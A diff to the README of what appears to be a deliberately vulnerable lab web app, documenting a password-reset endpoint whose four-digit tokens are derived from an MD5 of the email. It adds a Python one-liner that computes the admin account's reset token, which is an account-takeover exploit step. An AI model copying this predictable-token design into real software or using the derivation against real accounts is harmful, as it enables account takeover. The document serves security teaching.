@@ -246,14 +246,20 @@ curl -X POST http://127.0.0.1:5000/api/hash \
 
 ### /api/reset-password (POST) - Predictable Tokens
 ```bash
-# Generate reset token
+# Issue a reset token. The token is stored, not returned - like a real reset
+# email would be - but the response advertises how it is built.
 curl -X POST http://127.0.0.1:5000/api/reset-password \
   -H "Content-Type: application/json" \
   -d '{"email":"user@example.com"}'
 
-# Token is 4 digits (1000-9999) - brute-forceable
-# Tokens: 1000, 1001, 1002, ... 9999
+# Token is 4 digits (1000-9999) AND deterministic:
+#   int(md5(email.lower()), 16) % 9000 + 1000
+# So it falls to brute force or to derivation. Check with /api/reset-verify.
+python3 -c "import hashlib;e='admin@vulnshop.local';print(int(hashlib.md5(e.encode()).hexdigest(),16)%9000+1000)"
 ```
+
+> Every POST endpoint accepts **either** a JSON body or form-encoded fields.
+> `-d 'a=b'` and `-H 'Content-Type: application/json' -d '{"a":"b"}'` both work.
 
 ---
 
